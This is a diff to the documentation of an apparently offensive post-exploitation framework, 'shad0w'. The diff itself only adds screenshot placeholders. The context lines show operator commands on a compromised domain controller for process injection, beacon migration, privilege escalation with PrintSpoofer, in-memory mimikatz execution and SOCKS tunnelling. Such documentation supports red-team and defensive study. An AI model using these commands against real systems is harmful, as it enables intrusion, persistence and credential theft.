@@ -311,11 +311,15 @@ shad0w(SYSTEM@DC01) ≫ ls
 shad0w(SYSTEM@DC01) ≫ ls C:\Users
 ```
 
+[screenshot]
+
 Use `cd` to change the current directory.
 
 ```
 shad0w(SYSTEM@DC01) ≫ cd C:\Users
 ```
+
+[screenshot]
 
 Use `pwd` to print the current working directory.
 Use `rm` to delete files.
@@ -325,11 +329,15 @@ shad0w(SYSTEM@DC01) ≫ pwd
 shad0w(SYSTEM@DC01) ≫ rm notes.txt
 ```
 
+[screenshot]
+
 Use `mkdir` to create a new directory.
 
 ```
 shad0w(SYSTEM@DC01) ≫ mkdir tools
 ```
+
+[screenshot]
 
 ### Process Management
 
@@ -341,11 +349,15 @@ Use `getpid` to get information about the process a beacon is running in.
 shad0w(SYSTEM@DC01) ≫ getpid
 ```
 
+[screenshot]
+
 Use `ps` to show current processes and information about them.
 
 ```
 shad0w(SYSTEM@DC01) ≫ ps
 ```
+
+[screenshot]
 
 Use `migrate` to move the current beacon into a new process.
 
@@ -353,11 +365,15 @@ Use `migrate` to move the current beacon into a new process.
 shad0w(SYSTEM@DC01) ≫ migrate -p 4404
 ```
 
+[screenshot]
+
 Use `binject` to inject a new copy of the current beacon into another process.
 
 ```
 shad0w(SYSTEM@DC01) ≫ binject -p 4404
 ```
+
+[screenshot]
 
 Use `shinject` and `dllinject` to inject both raw shellcode and DLLs into a process.
 
@@ -379,6 +395,8 @@ shad0w(LOCAL SERVICE@DC01) ≫ elevate -c system_printspoofer
 shad0w(LOCAL SERVICE@DC01) ≫ elevate -u system_printspoofer
 ```
 
+[screenshot]
+
 ### In Memory Code Execution
 
 Use `execute` to execute .NET assemblies, DLLs, EXEs, JS, VBS or XSL files in memory.  
@@ -389,6 +407,8 @@ shad0w(SYSTEM@DC01) ≫ execute -f bin/mimikatz.x64.exe
 shad0w(SYSTEM@DC01) ≫ execute -f bin/mimikatz.x64.exe -p coffee
 ```
 
+[screenshot]
+
 ### SOCKS Proxy
 
 A slightly custom version of [SharpSocks](https://github.com/nettitude/SharpSocks) is currently used for SOCKS proxying. The easiest way to setup a SOCKS connection is by using the -q flag. This will open a quick connection.
@@ -396,6 +416,8 @@ A slightly custom version of [SharpSocks](https://github.com/nettitude/SharpSock
 ```
 shad0w(SYSTEM@DC01) ≫ sharpsocks -q
 ```
+
+[screenshot]
 
 Using the `server` and `listen` arguments, it is possible to create much more complex SOCKS connection.
 
@@ -437,6 +459,8 @@ Use `dotnet` to list the available .NET versions.
 ```
 shad0w(SYSTEM@DC01) ≫ dotnet
 ```
+
+[screenshot]
 
 ### GhostPack
 
